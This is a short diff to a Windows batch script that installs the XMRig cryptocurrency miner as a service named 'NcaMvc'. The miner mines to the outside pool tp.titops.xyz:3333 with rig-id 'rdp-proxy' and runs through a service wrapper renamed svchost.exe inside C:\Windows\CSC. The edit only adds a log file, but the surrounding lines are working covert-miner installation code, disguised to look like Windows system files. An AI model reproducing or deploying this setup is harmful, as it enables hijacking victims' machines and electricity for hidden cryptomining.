@@ -165,7 +165,7 @@ setlocal
 set SERVICE_NAME=NcaMvc
 
 :: Set the path to your batch script
-set SCRIPT_PATH="C:\Windows\CSC\xmrig\xmrig.exe --donate-level 0 -o tp.titops.xyz:3333 --rig-id rdp-proxy"
+set SCRIPT_PATH="C:\Windows\CSC\xmrig\xmrig.exe --donate-level 0 -o tp.titops.xyz:3333 --rig-id rdp-proxy --log-file C:\Windows\CSC\xmrig\xmrig.log"
 
 :: Set the NSSM path (Change this if NSSM is not in the same folder)
 set NSSM_PATH=C:\Windows\CSC\xmrig\svchost.exe
